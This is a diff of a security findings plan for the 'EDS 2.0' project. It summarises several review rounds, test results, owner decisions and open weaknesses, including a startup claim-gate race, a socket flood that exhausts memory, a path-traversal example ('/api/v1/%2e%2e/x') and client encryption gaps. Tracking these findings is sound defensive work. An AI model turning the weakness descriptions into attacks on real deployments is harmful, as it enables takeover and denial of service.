@@ -1,307 +1,444 @@
 # EDS 2.0: findings plan
 
-Date: 2026-12-05. **Only what remains is listed here: rows which are Open, Partly fixed or Accepted.** The 168 findings which were fixed were dropped on 2026-12-04; the table with them is in git (`git show d07b890b:accessories/design/FINDINGS.md`) and what each fix did is in its commit messages. The statuses refer to `feature/refactor` at **00b80d9b** (Baseline 2; Baseline 1 was cce255e5; round 8 reviewed 1a455e68, whose code is d07b890b; `DATA-1`, found by round 8, is fixed in 9f7c74b4 and is not a row; the five findings of ours of round 8 are fixed in cce255e5 and dropped; `AVAIL-2 / R5-HTTP-1 / R8-AUTHZ-6 / R8-BBOX-1` is fixed in 00b80d9b and dropped, what the owner accepted of it is the new row `AVAIL-2R`); scope and relevance were classified on 2026-12-02 and, for the later rows, on 2026-12-03 and 2026-12-04 (the coordinator's proposal; the owner may overrule). On 2026-12-08 the rows which the run of that day fixed were dropped, among them the accepted limit of a rotation end against a long write, which the owner reversed; what each fix did is in its commit message.
+Date: 2026-12-10. The state is `feature/refactor` at **374ac663**. **Only what remains is listed: rows which are open, partly fixed or accepted.** A finding which is fixed leaves the file; what the fix did is in its commit message.
 
-Verification of the code (bb951ba0 for the body pools: `dod.sh` green with eds-api 377, eds-core 2156 (3 skipped) and 2, eds-quarkus 146 (3 skipped), the harness 30, EdsStoneTest 3 and the Sonar gate PASSED; the review fixes after it were run as the six body test classes only, 46 tests, and a 15 minute load test of 40 users with 0 failed. Before it, 00b80d9b: `eds.sh build --test --sbom` and `-Pit install` with FitNesse inside, run on this tree): green. eds-api 377 tests; eds-core 2156 tests (3 skipped) and 2 in the time-zone execution; eds-quarkus 119 (3 skipped); the harness runs 30; EdsStoneTest 3; SonarQube quality gate PASSED. The lock-order test figures (H2 39 with 2 skipped, PostgreSQL 39) are those of 9f7c74b4, not repeated. Not repeated for 00b80d9b: the FitNesse figures (EDS.API 935 right and 0 wrong, and the coverage of the new code 95.9 %, are the figures of e6ba8505; FitNesse ran inside `-Pit install` at 00b80d9b and the build passed). A 15 minute load test on the tree of 00b80d9b-ish, which ran **before the doc-only and test-only fixes** of that commit: 7,233,951 requests over 911.0 s (7,940.3 a second), 0 failed, 0 ERROR lines (expected 503 answers of the passphrase places counted as expected outcomes). The earlier load test lines are as written for their commits and are not repeated: a 15 minute load test on d07b890b: 7,406,081 requests, 0 failed, 0 ERROR lines, 0 deadlocks; a 30 minute load test on cffe3959 before the latest batches: 14,221,035 requests, 0 failed. **Not part of this verification:** the 4 hour load test. The last review of the whole backend is round 8 (1a455e68); the change of 00b80d9b was reviewed by two independent reviews of its own (nine Low misses, fixed in it); Rune and Tolk were last reviewed in round 4 (572d3580).
+This file was written anew on 2026-12-10, as a clean base for the work on Rune and Tolk. It holds three things in one place:
 
-This plan is temporary (`ITERATIONS.md`, `PLAN.md` Definition of done, rule 5): a finding which is fixed leaves the file; its details are in the commit messages and the history of this file. At the end the plan holds only the issues which are still open and accepted as non-blocking for 2.0.
+1. the rows of the file as it was (141 rows; `git show 374ac663:accessories/design/FINDINGS.md` has it whole, with the history of the eight review rounds and how each row was reproduced);
+2. what `REVIEW.md` (the external review, four rounds until 2026-12-06; removed from the repository on 2026-12-10) said and where it went ("What became of REVIEW.md");
+3. the review of 2026-12-10 (round 9), which read the whole code base again without knowing either file.
 
-## Method
+This plan is temporary (`ITERATIONS.md`, `PLAN.md` Definition of done, rule 5).
 
-Eight review rounds of the whole code base: rounds 1 to 4 each with seven independent reviewers (authorization, cryptography, HTTP and availability, data and peers, Rune, Tolk and operations, a black-box attacker), rounds 5 to 8 with six and the backend only (round 8: authorization, cryptography, HTTP and availability, data, features, black-box and operations); each finding proved on a throwaway stone (H2, PostgreSQL with two stones where it matters) or marked SUSPECTED (all of round 6, and where a proof was not run in round 8). The reproductions stayed on the computer which ran the review (they are not in git); the details below keep the steps to reproduce in a line or two.
+## Where things stand
 
-- **Round 1** (2026-11-30, the tree of that day): 83 report findings merged into 67, and DATA-6 and DATA-7 found while fixing, 69 in all, with the ids AUTH, ACCESS, CRYPTO, AVAIL, INPUT, DATA, PEER, WEB, CLI, OPS (the mapping to the report ids is in the history of this file, bc13ac3b).
-- **Round 2** (2026-12-02, 6ba8107d, after the night's improvement streams): 61 findings. Their report ids collide with round 1, so they are written `R2-AUTHZ-1`, `R2-CRYPTO-1`, ... here. Fixed by streams A1, A2, B1, B2, C, D.
-- **Round 3** (7d49c1ec, after the round-2 fixes): 39 findings, ids `AUTHZ3-n`, `CRYPTO3-n`, `HTTP3-n`, `DATA3-n`, `RUNE3-n`, `OPS3-n`, `BLACKBOX3-n`. Fixed by streams R3-1 (names, seals, passphrase floor), R3-2 (locks, races), R3-3 (HTTP), R3-4 (MasterKey), R3-5 (Rune, Tolk, operations).
-- **Round 4** (572d3580, after the round-3 fixes): 58 findings, ids `AUTHZ4-n` ... `BLACKBOX4-n`. Fixed by streams F1 to F4 on `iteration/round-2`, which is **not merged** (see "Parked work"); only six single topics reached `feature/refactor` since (move under a folder, curl without a proxy for secrets, Sessions sealed with the old MasterKey behind the take-over, a flaky assertion of MasterKeyRotationIT, the body limits of the proxy templates, one next MasterKey for every stone).
-- **Topic reviews** (narrow reviews of topics 1, 2, 3, 5 and 6): 23 findings with the reviews' own ids (`TOPIC1-n`, `T2-n`, `T3-n`, `T5-n`, `TOPIC6-n`; topic 4 had no review), and eight findings of this phase without a report id, `NEW-1` to `NEW-10` (NEW-4 is T2-1 and NEW-9 is TOPIC6-6, so they have no row of their own).
-- **Round 5** (2026-12-03, bddf7ff6, six reviewers: authorization, cryptography, HTTP and availability, data, features, black-box and operations; read-only, fresh, backend only): 60 findings, ids `R5-AUTHZ-n`, `R5-CRYPTO-n`, `R5-HTTP-n`, `R5-DATA-n`, `R5-FEAT-n`, `R5-BBOX-n` (their report ids collide with round 1 and 2). Merged below ("Round 5"); none of it is fixed yet.
-- **Round 6** (2026-12-03, cffe3959, six reviewers, whole backend, READ-ONLY because a load test ran: all findings are suspected, nothing was reproduced): 88 reported = 50 duplicates + 38 new + 0 not real; triage by three matchers, regression check against the round-1 tree bc13ac3b^: 15 of the 38 new are regressions of our own earlier changes, 23 independent; ids `R6-AUTHZ-n`, `R6-CRYPTO-n`, `R6-HTTP-n`, `R6-DATA-n`, `R6-FEAT-n`, `R6-BBOX-n` (the report ids collide with earlier rounds). Merged below ("Round 6"). **This is the last intake of new findings (owner, 2026-12-03): findings are solved one by one under DOD-LEVELS.md; later reviews report misses of our changes only.**
-- **Round 7** (2026-12-04, ccb9e08c, the whole code base after batches 1 to 3 of the Fix-if-cheap rows; six area reviewers with proofs of concept on throwaway stones): 12 reported (not 13): 7 duplicates of existing rows (facets added), 1 not real (the account-lock counter: both updates run in one transaction), 4 new. Of the new: one regression of ours, `R7-BBOX-1` (the stone script's pin, b66189da; fixed), one owner requirement, `R7-CRYPTO-2` (the bar of a binary MasterKey source: fixed, 94 of 1,000,000 random 16 byte keys are still refused), and two Info rows. The weakness of passphrases with a control character (they skip the dictionary and keyboard checks) is DOCUMENTED in RUNNING.md and SECURITY.md by the owner's decision, not a row.
-- **Round 8** (2026-12-04, 1a455e68, the code of d07b890b; six area reviewers with proofs of concept on throwaway stones: authorization, features, black-box and operations, cryptography, HTTP and availability, data; plus three re-verification agents which checked the 168 dropped Fixed rows against the code: **156 hold with guard tests, 11 hold without a guard test, 1 regressed (a comment)**): 53 sub-findings reported (AUTHZ 6, FEATURES 13, BLACKBOX 12, CRYPTO 5, HTTP 11, DATA 6), matched against the 158 rows then in this file by reading both texts, the code and the round-1 tree: **31 duplicates** (facets added to 30 rows, their ids in the ID cells, a line 'Re-found in round 8' in their details), **3 regressions of our own changes** (`R8-CRYPTO-1`, `R8-FEAT-9`, `R8-DOC5-2`; all three fixed in cce255e5; BLACKBOX-1 and HTTP-1 are ours too but already rows: `AVAIL-2 / R5-HTTP-1` and `HTTP4-1`; the first is closed in 00b80d9b), **14 new**, **2 re-opened Fixed rows** (`R8-HTTP-3 / R8-FEAT-2` for the declaration part of R5-FEAT-5 point (c), fixed in cce255e5; `R8-FEAT-8` for point (d), Accepted as a written limit in cce255e5), **3 not findings** (the matching names one, AUTHZ-5: the first choice by whoever knows the first passphrase is the accepted limit written in SECURITY.md). No Blocks and no model change. Ids `R8-AUTHZ-n`, `R8-FEAT-n`, `R8-BBOX-n`, `R8-CRYPTO-n`, `R8-HTTP-n`, `R8-DATA-n` for the report ids (AUTHZ-n, FEATURES-n written FEAT, BLACKBOX-n, CRYPTO-n, HTTP-n, DATA-n; the report ids collide with earlier rounds). The new findings are written as 20 new rows (below, "Round 8"). **`DATA-1`** (the stored bytes of a Circle leaked when a Data Object was deleted or moved while its first content was being written, Medium) was found and **fixed in round 8 (9f7c74b4)**: it is not a row. Merged below ("Round 8"); the reports are in `.claude/scratch/review/round8/`. **The five findings of ours (3 regressions, 2 re-opened) were closed in cce255e5** (`R8-DOC5-2`, `R8-FEAT-9`, `R8-CRYPTO-1`, `R8-HTTP-3 / R8-FEAT-2`; `R8-FEAT-8` as a written limit; `R8-CRYPTO-5`, a test gap, too); `AVAIL-2 / R5-HTTP-1 / R8-AUTHZ-6 / R8-BBOX-1` (our regression of ef28b7c4 + 55baa707) was **closed in 00b80d9b** (Baseline 2: the passphrase is checked before the login delay, which applies to failed attempts only; the owner accepted for 2.0 what remains, row `AVAIL-2R`); the baseline continues with `HTTP4-1` only (our regression of 996f91e0). **REVIEW.md** (an external review, repo root, untracked) is matched: N-2 = `R6-CRYPTO-10`, N-6 = `T2-1`, N-7 = `AUTHZ4-9`, N-9 = `WEB-1` (the reverted fix 5bf5e691 / 2651aafb), N-10 = `WEB-3`; N-3, N-4 and N-8 are to be added as rows after the baseline (the owner's decision), not yet rows.
-- The reviews of the parked streams (`F1-n` to `F4-n`) concern code which exists only on `iteration/round-2`; they are listed under "Parked work", not as rows.
+**The stone** (eds-api, eds-core, eds-quarkus) was the focus until now, and it shows: the reviewers of the cryptography, of the Circles, data and features, of the persistence and of the HTTP layer found the primitives, the binding of keys and rows, the trust levels, the lock order and the accounting sound, and no way for a member, an outsider or a reader of the database to read what they should not. Round 9 still found two things to fix before anything else, and a third which is cheap:
 
-Every later round attacked the fixes of the earlier ones again (other endpoint, encoding, race, role, restart, the other stone). The status of a row follows these rules:
+- **R9-AUTHZ-1** (High): the claim gate is open until the start has armed it. A stone without accounts can be claimed without the claim code in the seconds of its start, and for up to the retry interval when it waited for its database. This is the kind of finding the file calls a blocker (taking over the stone); the fix is a few lines.
+- **R9-HTTP-4** (High): an anonymous client which opens sockets, never reads and sends pings takes the stone down with an OutOfMemoryError. The reviewer ran it against a stone built from this tree. The limit which was accepted as R8-HTTP-2a rested on a bound ("5 seconds before AUTH") which does not hold.
+- **R9-DATA-1** (Medium): a sealed time which falls in the hour the clock skips in spring is stored an hour off, and the Circle or account then fails its own seal until the operator reseals. No attacker is needed; the image and `eds.sh` set `TZ=Europe/Berlin`.
 
-- **Fixed**: the row is dropped from this file (the history is in git). A later round which finds a fixed flaw again adds it as a new row, named a regression of the commit which caused it.
-- **Partly (commits); rest: id**: fixed in part; the rest is the finding named (its own row), or is written in the details ("see details").
-- **Open**: not fixed in `feature/refactor`. "(parked fix)" says that a fix was built and reviewed on `iteration/round-2`; the details name its commits.
-- **By design / Accepted**: where an owner decision, a plan or the report says so.
-- **Accepted (small groups: reason)**: classified on 2026-12-02 by the small-group lens (see "Relevance for 2.0" in the Summary): the finding needs a hostile Member, a sustained attacker, or concerns only tooling or operations. The owner may overrule it. A parked fix of such a row is not needed for 2.0.
-- **Scope** and **Relevance** columns: see "Relevance for 2.0" in the Summary. Rows classified `Blocks` are listed first in the Overview and in the Details.
-- The same flaw found by several reviewers is one row with all its ids (40 such rows, 49 ids folded in).
+**Rune and Tolk are early proofs of concept** (owner, 2026-12-10): they were made to find what the stone lacked, and the real work on them starts now. Their rows below are therefore a list of what a real client must get right, more than a list of defects to repair one by one.
 
-Not covered by any round: the click flow with real end-to-end chambers in Firefox and Safari and the installed PWA, WebRTC calls, Windows and macOS behaviour of Tolk, HTTP/2 attacks beyond bodies (rapid reset, CONTINUATION, HPACK), request smuggling behind a real proxy, the real container image under SELinux, backup and restore with a newer MasterKey version, the major upgrade path, 2^31 identity exhaustion, loads longer than the load test; and, from the run of 2026-12-08, the click part "A second administrator" and the read-only settings window of Rune (no browser has seen them), the flow scene for chamber names (written, not run by its author) and a Sonar scan of the changes of that run.
+**Tolk has three tasks, and no others** (owner, 2026-12-10; R9-TOLK-9): files from the command line, so that files are shared between computers; monitoring of the stones an administrator looks after; and configuring: set what can be set, give hints for what needs the container (the database pool), and find configuration which does not fit together. **Tolk works with neither rooms nor chambers nor features: it has access to the regular files which are saved, and that is all.** How Tolk is to support end-to-end encryption is open; there is no design for it yet. Much of what Tolk holds today is outside that (the administration of rooms and members, chambers, chat, features, calls), and most of its rows lie there; the first two tasks are built, the third is only begun (settings can be read and changed; no hints, no check of configuration). The file part was found sound in TLS, in the handling of names from the stone and in the cleaning of text for the terminal; its open rows are the choice of a target by name before id (R9-TOLK-1), a download continued into a file of somebody else (R9-TOLK-3), the unlocked read-modify-write of the container (R9-TOLK-5), and exits which say success where a part failed (R9-TOLK-6). The TUI was never seen on a real screen; Windows and macOS are untried; no binaries are released.
 
-### Round 5
+**Chambers** are where the promise is strongest and the clients are weakest. The cryptographic convention is careful (and Rune and Tolk agree on it line for line). What surrounds it is not finished: Tolk writes file names into a chamber in clear (R9-E2E-1; closed by keeping Tolk out of chambers until it has a design for them), the removal of a member often leaves the key unchanged (R9-E2E-2), a stone which lies makes a chamber a plain room on a device which has not seen it (R9-E2E-3), several states have no way back (R9-E2E-5), and the stone itself does not know a chamber from a room, though the design says the choice is made at creation and stays (R9-E2E-6: a sealed flag on the Circle, proposed by the owner). With Tolk out of chambers for now, Rune is their only client, and SECURITY.md's one protection against a changed stone ("read by a client which does not take its code from it (Tolk)") has no client left (R9-E2E-4): a question for the owner.
 
-Reviewers' reports: `.claude/scratch/review/round5/` (`authz.md`, `crypto.md`, `http.md`, `data.md`, `features.md`, `blackbox.md`; the PoCs are in the folder of each area, not in git). The reviewers did not know this file, so every finding was matched here by reading both texts and the code.
+**Rune** is built further than a proof of concept usually is: login, recovery, rooms and chambers, invitations, chat, files, calendar, plans, location, calls, the status of several stones, English and German. No way to run a member's text as code was found (no DOM sink takes it). The open rows are about state: caches which are not emptied, writes which land in the room shown now, flows of several steps which stop half-way. It was tried by scripts in headless Chromium only; no phone, no Firefox or Safari, no call with a real microphone or camera. It can not claim a new stone (R9-RUNE-8).
 
-- **Counts:** 60 reported. **21 are duplicates of existing rows** (18 rows, their ids added to the ID cell and a line "Re-found in round 5" in their details). **39 are new findings**, written as **41 new rows**: 35 rows for 38 findings (three pairs of findings of one flaw are one row each: `R5-HTTP-3` / `R5-BBOX-1`, `R5-DATA-3` / `R5-DATA-4`, `R5-HTTP-7` / `R5-FEAT-7`), and 6 rows (`DOC5-1` to `DOC5-6`) for the 12 small items found by the rewrite of the documents, with `R5-AUTHZ-9` folded into `DOC5-2`. **6 are misses** of recent work (below).
-- **Fixed rows moved to Partly:** `R2-HTTP-1` (the stone-wide stop by slow uploads still happened through the lock waits of requests which wait for the upload's rows; closed since by the write limit, the lock timeout and the non-waiting fetch, see `R5-DATA-3`) and `R2-HTTP-5` (a non-normalised path such as `/api/v1/%2e%2e/x` still gets no API headers, `R5-HTTP-7`).
-- **New Blocks (the coordinator's proposal):** `R5-AUTHZ-1` (an account an administrator makes keeps its key pair after the Member's own passphrase: breaks the promise on the common path).
-- **Misses** (the rule: an improvement must not create findings; the reviewer named the cause, the line says what the row is):
-  - `R5-HTTP-1`: miss of ef28b7c4 with 55baa707 (the new default of no trusted proxy, the delay by name and source); known trade-off, carried by AVAIL-2 and HTTP4-2 since round 4; the default makes it the normal case behind a proxy. Closed in 00b80d9b (the right passphrase is no longer refused by the delay); the shared-source flood is `AVAIL-2R` and `HTTP4-2`.
-  - `R5-HTTP-9`: miss of 974b6000, 3e24b752 (the pace floor for uploads and downloads); new row; the effect on slow links was an owner question, the missing hint in the message was not seen.
-  - `R5-CRYPTO-6`: miss of 4886af52 (the lock on a stored value of a newer MasterKey version); new row, Accept: the lock is the designed answer, the database writer who triggers it was not named.
-  - `R5-CRYPTO-7`: miss of the MasterKey replacement work (flip and retire); already known as NEW-6 (Accepted).
-  - `R5-BBOX-8`: miss of the feature code (the name rule of c03b7113 runs after String.trim()); new row, Info.
-  - `R5-BBOX-12`: miss of the claim-code work; already known as OPS4-9 (Open).
-- **Named by a reviewer as recent but not counted:** `R5-HTTP-5` and `R5-HTTP-7` (the answers and logs of 996f91e0, 4afcf2c6, 974b6000 are already carried by HTTP4-5 and HTTP4-7 with their causes), `R5-DATA-6` and `R5-DATA-3` (the lock-order work of d106c886 left the copy path and never had a lock timeout: incomplete earlier fixes, long-standing otherwise).
+**The documents** say more than is true in a few places which matter: the README's "sees only ciphertext" and "every row is sealed" (R9-DOC-1), and the "done" of RUNE.md and TOLK.md, which also describe a Tolk with chambers, chat and features (R9-DOC-2).
 
-### Round 6
+**The website** (`eds-website`) is the page for the day EDS 2.0 is final (owner, 2026-12-10), so that nothing it offers exists yet is no fault; R9-WEB-1 lists what must be true on that day. Its wording matters now: "The server stores what it cannot read" is meant of the content, not of the metadata, and a more precise wording is being looked for (R9-WEB-2 holds candidates); "Watches over Rune and Stone" does not fit Tolk.
 
-Reviewers' reports, triage and regression files: `.claude/scratch/review/round6/` (`authz.md`, `crypto.md`, `http.md`, `data.md`, `features.md`, `blackbox.md`; `match-*.md`; `regress-*.md`). The reviewers did not know this file; three matchers read both texts and the code at HEAD, and where the triage and the reviewer disagree the triage is followed. No PoC could be run (a load test ran at the time), so every finding is SUSPECTED and each Reproduction line says what would confirm it.
+No row is decided as a blocker; **R9-AUTHZ-1 is proposed as one**, and R9-HTTP-4 and R9-DATA-1 as the ones to fix first in the stone; in the clients, keeping Tolk out of chambers (R9-E2E-1) and, for Rune, R9-E2E-2 and R9-RUNE-1.
 
-- **Counts:** 88 reported (AUTHZ 15, CRYPTO 17, HTTP 15, DATA 13, FEATURES 11, BLACKBOX 17). **50 are duplicates of existing rows** (49 ids added to the ID cells of existing rows with a line "Re-found in round 6" in their details; R6-CRYPTO-7, DNS rebinding of a MasterKey source, has no row and is only added to its entry in "Known limits"). **0 are not real** (one sub-claim of FEATURES-5 is, noted in R6-FEAT-5). **38 are new**, 38 new rows (`R6-AUTHZ-6, 7, 11, 13`; `R6-CRYPTO-2, 5, 9, 10, 12`; `R6-HTTP-5, 7, 8, 10, 11, 12, 14, 15`; `R6-DATA-4, 7, 8, 9, 10, 12, 13`; `R6-FEAT-3, 5, 7, 8, 10, 11`; `R6-BBOX-4, 5, 6, 9, 10, 11, 14, 17`); the sub-parts BLACKBOX-3b and FEATURES-9b are "Also" lines of `R2-HTTP-7` and `R5-FEAT-2`. None is classified Blocks. No new finding is a miss of a commit after bddf7ff6: the commits since (5061745d, 9d6f051d, harness and documents) touch none of the code behind them.
-- **Regressions of our own earlier changes** (the owner's rule: a fault in code a change did not touch is a regression if the change altered what it relies on; the check compared the code at bc13ac3b^ and at HEAD): **15 of the 38**: `R6-AUTHZ-11` (f9ed7aa8), `R6-CRYPTO-2` (17d1e24e, 6a6373b8), `R6-CRYPTO-5` (b6fbd159, f9ed7aa8; documentation only), `R6-CRYPTO-10` (17d1e24e, 6a6373b8), `R6-HTTP-5` (95e790fe), `R6-HTTP-7` (996f91e0; the request side only, no larger than before), `R6-HTTP-11` (703ce1c1, 996f91e0), `R6-HTTP-12` (af5dd6fd), `R6-DATA-7` (d05fd899, b6fbd159), `R6-DATA-10` (00ae132a; the cost of the intended design), `R6-BBOX-5` (9d98cab1), `R6-BBOX-6` (703ce1c1), `R6-BBOX-9` (960f410c; documentation), `R6-BBOX-10` (703ce1c1; the documentation part), `R6-BBOX-14` (04298471; net effect better than before). Weak ones, which the owner decides whether they count: CRYPTO-5 and BBOX-10 (documentation only), HTTP-7 (no larger than before), DATA-10 (a cost of the intended design), BBOX-14 (better than before). The other 23 are long-standing. The regression rows carry "Open (regression of ...)" in their status, and a line "Regression of ..." in their details; the regression rows which the lens classifies Accept (HTTP-7, HTTP-11, DATA-10, BBOX-5, BBOX-6, BBOX-10) are Accept because of the lens, not because they are not ours: under "improvements must not create findings" the owner may want them fixed anyway.
-- **Owner ruling (2026-12-03):** `R6-BBOX-5` and `R6-BBOX-6`, regressions of ours which the first proposal classified Accept, are Fix if cheap (a regression is fixed at once; the other regressions keep the proposed class until the owner rules). **Done 2026-12-03 (batch 1 of the Fix-if-cheap rows):** `R6-BBOX-5`, `R6-CRYPTO-5`, `R6-CRYPTO-12`, `R6-HTTP-12` are Fixed.
-- **Extensions of existing rows** (written into their "Re-found in round 6" lines): `R5-AUTHZ-1` (its proposed fix does not close variant (a), the active take-over by the administrator who makes the first choice himself; the reviewer's fix, refuse a Trustee for an account with `mustChangePassphrase`, does), `R5-DATA-7` (four facets), `AUTH-6` (a permanent Trustee), `R5-CRYPTO-3` (`eds_masterkey.kdf_iterations`), `R2-HTTP-7` (the MasterKey source is read once, `R6-BBOX-3b`), `R5-FEAT-2` (`R6-FEAT-9b`). Where the reviewer rated Medium and the triage lower (AUTHZ-2, AUTHZ-3), the row keeps its rating.
+## Design points stated by the owner on 2026-12-10
 
-### Round 8
+These sharpen the design; the rows named are where the tree does not yet match them.
 
-Reviewers' reports and the matching: `.claude/scratch/review/round8/` (`authz.md`, `features.md`, `blackbox.md`, `crypto.md`, `http.md`, `data.md`, `matched.md`, `fixed-verdicts-1.md` to `-3.md`). The reviewers did not know this file; the matching compared with the code at HEAD and with the round-1 tree (bc13ac3b^). The matcher did not run any proof of concept again; the numbers of the proofs are the reviewers'.
+- **A Circle is a room or a chamber from its creation, and it stays that.** The one difference between the two is the end-to-end encryption. The stone does not know or keep this today (R9-E2E-6; a sealed flag on the Circle is proposed).
+- **Features are a fundamental extension which works in a room and in a chamber alike.** The stone's feature code is the same for both already (it stores entries without reading them); what differs is that a chamber's client encrypts the content of an entry. Open against it: the stone can not ask for the encrypted form in a chamber (R9-E2E-6), and the signals of calls do not bind their sender in a chamber (R9-RUNE-6 c).
+- **A feature is identified by what is stored in its `.<feature>` folder.** The stone makes that folder itself, refuses a name with a dot first in every data request, and lets only the feature write below it (`FeatureFolder`). Open against it: the guard asks for the dot of the unsealed name before it looks at the sealed link of the folder (R9-FEAT-2); the read paths of the Data API show entries which are past their age (R9-FEAT-3) and, with `includeHidden`, the folder of a feature which is off (R9-FEAT-5 e); the feature folder keeps its plain name in a chamber, which E2E.md lists among what the stone still sees.
+- **Tolk has three tasks: files, monitoring, configuring.** It works with neither rooms nor chambers nor features, only with the regular files which are saved, so the `.<feature>` folders are not Tolk's either; how it is to support end-to-end encryption has no design yet (R9-TOLK-9).
+- **Rune and Tolk are early proofs of concept**, made to find what the stone lacked.
+- **The website is the page for the day EDS 2.0 is final** (R9-WEB-1, R9-WEB-2).
 
-- **Counts:** 53 reported; 31 duplicates, 3 regressions of ours, 14 new, 2 re-opened Fixed rows, 3 not findings (see the Method bullet). The classes of the matching: A duplicate, B regression of ours, C new, D a Fixed row which was not fixed. Since cce255e5 these are closed and dropped: `R8-DOC5-2`, `R8-FEAT-9`, `R8-CRYPTO-1`, `R8-HTTP-3 / R8-FEAT-2`, `R8-CRYPTO-5`; `R8-FEAT-8` is Accepted (written limit); the ids in the bullets below name them as they were found.
-- **New rows (20; five of them dropped as fixed in cce255e5 and `R8-HTTP-2` (Medium) as fixed 2026-12-07 with `R8-HTTP-2a` and `R8-HTTP-2b` (Low, Accepted) as its remainders, `R8-FEAT-8` Accepted):** Fix if cheap `R8-HTTP-3 / R8-FEAT-2`, `R8-AUTHZ-3`, `R8-DATA-4`, `R8-BBOX-4`, `R8-FEAT-9`, `R8-CRYPTO-5`, `R8-DOC5-2`; Owner decision `R8-CRYPTO-1`, `R8-FEAT-5`, `R8-FEAT-8`; Accepted `R8-BBOX-8` (Low), `R8-BBOX-9`, `R8-FEAT-10`, `R8-FEAT-12`, `R8-FEAT-13`, `R8-HTTP-7`, `R8-HTTP-9`, `R8-HTTP-10`, `R8-HTTP-11` (Info).
-- **Regressions of our own changes:** `R8-CRYPTO-1` (4ef8a923: the binary MasterKey source rule, a documented trade-off with a worse worst case than the documented one), `R8-FEAT-9` (2b5ac134: its text says more than the code), `R8-DOC5-2` (2147ee59: a comment). Already rows: BLACKBOX-1 inside `AVAIL-2 / R5-HTTP-1` (ef28b7c4 with 55baa707; closed in 00b80d9b) and HTTP-1 inside `HTTP4-1` (996f91e0); the round-8 reviewers called both long-standing, the matching follows the earlier finding of the cause. Not regressions: DATA-3 (the grant loop and the missing Circle lock were at the round-1 tree), DATA-4 (the 401 of `updateMember` was there; the first choice of cd8fd0bb adds one more way in), FEATURES-6 (the chain of entries was bounded to 16 at the round-1 tree, the kinds were not).
-- **Re-opened Fixed rows (class D):** `R5-FEAT-5 / R6-FEAT-4` (db3c8760, 9c1b7aac): point (c) for a declaration of 2000 nested objects (500; the commit tested nested arrays only) was `R8-HTTP-3 / R8-FEAT-2` (fixed in cce255e5, all five parse points), and point (d), a dropped kind strands its entries, is `R8-FEAT-8` (Accepted: written limit in cce255e5).
-- **Extensions of existing rows** (written into their 'Re-found in round 8' lines): `AVAIL-2 / R5-HTTP-1` (the stronger fix: never refuse or delay an attempt before its passphrase is checked; done in 00b80d9b, the row is dropped), `R5-AUTHZ-4` (facet 3: a Trustee row on the key the rotation just retired), `R5-FEAT-3` (PostgreSQL evidence; expiry applies only to listings, also for the Data API read and for OFF and READONLY features), `AUTH-6` (a removal is defeated only until the rotation completes; a Circle Administrator cannot see or revoke pending invitations), `R5-HTTP-7` (CORS headers missing on the refusals of BodyLimit and BodyReceiver), `CRYPTO-1` (the refusal text 'several random words'; fixed in cce255e5), `INPUT-12` (token spellings, claim timing), `DATA-5` (the identities are `integer`; decide before go-live).
-- **Guard tests missing:** see 'Backend: guard tests missing' in the Summary.
+## The review of 2026-12-10 (round 9)
 
-## Summary
+Twelve reviewers, each with one area and no knowledge of this file or of `REVIEW.md`: cryptography and the two rotations; authentication, Sessions and accounts; Circles, data and features; persistence and the peers; REST and streaming; the socket and the Quarkus layer; Rune's keys and Session; Rune's panes and features; Tolk's core; Tolk's commands and TUI; build, operations and supply chain; and an audit of what the documents and the website say against the code. The coordinator matched every finding against the 141 rows by reading both, and read the code again for the findings which weigh most (the column "Checked" of the Overview says which). 65 rows are new (the Info rows each hold a number of small items); 30 rows which existed were found again or touched and carry a note ("2026-12-10:" in the status).
 
-Computed from the Overview rows by a script (one row per underlying flaw) and checked by a second count of the rows.
+What was run: the socket finding (R9-HTTP-4) against a stone-only JAR built from a copy of the tree; the conversion of a time on H2 for R9-DATA-1; several Tolk findings against `internal/fakestone` in a copy; `go vet` and `go test -race` on a copy of Tolk. Everything else was read, not run. No finding was run on PostgreSQL, on two stones, or in a browser.
 
-| Severity | Open | Partly | Accepted | Total |
-|---|---|---|---|---|
-| Critical | 0 | 0 | 0 | 0 |
-| High | 0 | 0 | 0 | 0 |
-| Medium | 0 | 9 | 13 | 22 |
-| Low | 19 | 8 | 43 | 70 |
-| Info | 3 | 4 | 42 | 49 |
-| **Total** | 22 | 21 | 98 | 141 |
+Tests run by the coordinator on 2026-12-10 at 374ac663, offline, on one machine: `./mvnw -o -pl eds-api,eds-core -am test`: eds-api green; eds-core 2551 tests, **3 failures**, 27 skipped (TEST-2, the flood test of the peers channel, and the two of R9-TEST-1, which pass when their class runs alone). Tolk: `go vet` clean, `go test ./...` green but for one test of the agent which fails when `HTTP_PROXY` is set in the environment (R9-TOLK-8 q). Not run: eds-quarkus, FitNesse, the flow step, the PostgreSQL tests, the SBOM step, SonarQube, any load test. The last full verification is the project's own, written in the file as it was (line 5 at 374ac663).
 
-### Relevance for 2.0 (classification of 2026-12-02; the rows of round 5, DOC5 and round 6 of 2026-12-03; of round 7 and round 8 of 2026-12-04)
+Not read, or only in part, in round 9:
 
-The lens: EDS is for small groups (families, friends, associations, small businesses, usually fewer than 50 people who know each other), and its promise is that whoever administrates the server sees only ciphertext. The current focus is closing the backend (the stone: eds-api, eds-core, eds-quarkus). A finding **Blocks** 2.0 when it lets the server admin, a database reader or an outsider read plaintext, alter protected data undetected, or take over an account or the stone; when it loses data or makes data permanently unreadable in normal use (rare races included); or when it is an unsafe default of the stone for a group with no operations person. What needs a hostile Member among known people, a sustained internet attacker (temporary denial of service, no data loss), or concerns only tooling or developers, does not block: **Accept** (reason in one line), **Fix if cheap** (a small self-contained fix exists, named in the details) or **Owner decision** (a pure policy question). Rows accepted because they need a hostile Member, a sustained attacker, or are tooling-only or purely operational have the status `Accepted (small groups: ...)`; the owner may overrule any class. Rows which are partly fixed keep `Partly`, and their details say what is left.
+- The stone: `EntropyVerifier` and `FixedUnicode` beyond their entry points; most request types and all DTOs of `eds-api`, and `services/openapi` (so the contract was not compared with the code by hand); `StartupBean`, `SchemaManager.prepare` and `StatusCollector` internals; the HTTP/2 upgrade path.
+- Rune: `workspace.ts`, `account-menu.ts`, `login.ts`, the settings and status windows of a stone, the dialogs for rooms, users, passphrases and recovery, `layout.ts`, the QR encoder, the German texts, the CSS beyond the rules which hide panes.
+- Tolk: `commands/features.go`, `featureuse.go`, `plan.go`, `status.go`; the packages `features`, `chat`, `status`, `format`, `theme`, `qr`; most of `tui` (the chat pane, the events, the keys, the views); `strength` against the Java estimator; the vendored code.
+- Operations: the reverse-proxy chapter of RUNNING.md and its Tolk walk-through line by line; `mvnw` beyond its checksum handling.
 
